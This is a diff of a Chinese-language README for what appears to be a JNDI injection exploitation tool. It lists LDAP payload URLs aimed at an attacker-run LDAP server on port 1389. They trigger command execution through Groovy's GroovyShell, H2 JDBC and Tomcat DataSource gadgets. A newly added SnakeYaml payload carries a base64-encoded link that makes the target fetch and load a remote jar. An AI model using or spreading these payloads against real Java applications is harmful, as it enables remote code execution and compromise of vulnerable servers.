@@ -27,7 +27,7 @@ tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 
 
 # Groovy
 
-通过 groovy.lang.GroovyShell 来构造命令执行。
+依赖: groovy.lang.GroovyShell
 
 ```
 ldap://127.0.0.1:1389/groovy/command/calc
@@ -67,4 +67,10 @@ ldap://127.0.0.1:1389/jdbc1/org.h2.Driver/org.apache.tomcat.jdbc.pool.DataSource
 ldap://127.0.0.1:1389/ldap2rmi/rmi参数
 ```
 
+# SnakeYaml
 
+依赖：org.yaml.snakeyaml.Yaml
+
+```
+ldap://127.0.0.1:1389/snakeyaml/url/base64/aHR0cDovLzEyNy4wLjAuMS8xLmphcg==
+```
